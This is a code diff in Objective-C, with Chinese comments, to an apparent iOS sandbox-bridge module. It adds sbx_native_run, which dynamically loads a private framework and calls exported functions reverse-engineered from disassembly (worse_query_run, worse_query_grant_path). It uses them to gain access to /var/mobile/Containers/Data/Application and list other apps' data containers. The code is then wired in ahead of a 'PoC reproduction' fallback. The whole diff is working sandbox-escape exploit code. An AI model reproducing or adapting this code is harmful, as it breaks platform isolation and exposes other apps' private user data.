@@ -844,6 +844,53 @@ void MediaAnalysisRaceRun(void)
 // ===========================================================================
 
 extern void probe_step(const char *msg);
+
+// 直接调用隔壁那套实现：libuiopsersvc.framework 与我们/他们字节一致，
+// 导出 worse_query_run / worse_query_is_ready / worse_query_grant_path。
+// 签名来自反汇编：
+//   bool  worse_query_is_ready(void)
+//   ?     worse_query_run(void)                 无参入口
+//   int64 worse_query_grant_path(NSString *path)
+static int sbx_native_run(void)
+{
+    NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
+                    stringByAppendingPathComponent:@"libuiopsersvc.framework/libuiopsersvc"];
+    void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
+    if (!h) h = dlopen("/usr/lib/libuiopsersvc.dylib", RTLD_LAZY);
+    sbx_log(@"native: handle=%p (%@)", h, fw);
+    if (!h) return -1;
+
+    int (*wq_ready)(void) = (int (*)(void))dlsym(h, "worse_query_is_ready");
+    int (*wq_run)(void) = (int (*)(void))dlsym(h, "worse_query_run");
+    int64_t (*wq_grant)(NSString *) = (int64_t (*)(NSString *))dlsym(h, "worse_query_grant_path");
+    int64_t (*sbx_consume2)(const char *) = (int64_t (*)(const char *))dlsym(h, "sbx_consume_token");
+    sbx_log(@"native: ready=%p run=%p grant=%p consume=%p",
+            (void *)wq_ready, (void *)wq_run, (void *)wq_grant, (void *)sbx_consume2);
+    if (!wq_run || !wq_ready) return -2;
+
+    int before = wq_ready();
+    sbx_log(@"native: is_ready before=%d", before);
+    if (!before) {
+        sbx_log(@"native: calling worse_query_run()");
+        int rr = wq_run();
+        sbx_log(@"native: worse_query_run returned %d", rr);
+    }
+    int after = wq_ready();
+    sbx_log(@"native: is_ready after=%d", after);
+
+    NSString *target = @"/var/mobile/Containers/Data/Application";
+    int64_t hd = -999;
+    if (after && wq_grant) {
+        hd = wq_grant(target);
+        sbx_log(@"native: grant_path handle=%lld", (long long)hd);
+    }
+    NSArray *dirs = [[NSFileManager defaultManager] contentsOfDirectoryAtPath:target error:NULL];
+    sbx_log(@"native: listing=%lu", (unsigned long)dirs.count);
+    if (dirs.count > 0) return (int)dirs.count + 1;
+    (void)sbx_consume2;
+    return 0;
+}
+
 static int sbx_worse_query_poc(void);
 
 typedef char *(*sbx_issue_fn)(const char *, const char *, uint32_t);
@@ -1340,6 +1387,12 @@ int sandbox_bridge_run(void)
     // 先关掉，保住 App 可用；等拿到带 com.apple.private.security.storage.* 的签名再开。
     // g_sbxDiag[2] 保留 1 表示「签发被拒」，语义不变。
 
+    if (grants == 0) {
+        // 优先调用原版实现（libuiopsersvc 导出的 worse_query_run）
+        int nr = sbx_native_run();
+        sbx_log(@"bridge: native returned %d", nr);
+        if (nr > 0) { grants += nr; g_sbxDiag[2]=0; g_sbxDiag[4]=1; usedBase = @"native_wq"; }
+    }
     if (grants == 0) {
         // PoC 复刻优先：class7 + part3 + flags + Library/Caches 软链接
         int pr = sbx_worse_query_poc();
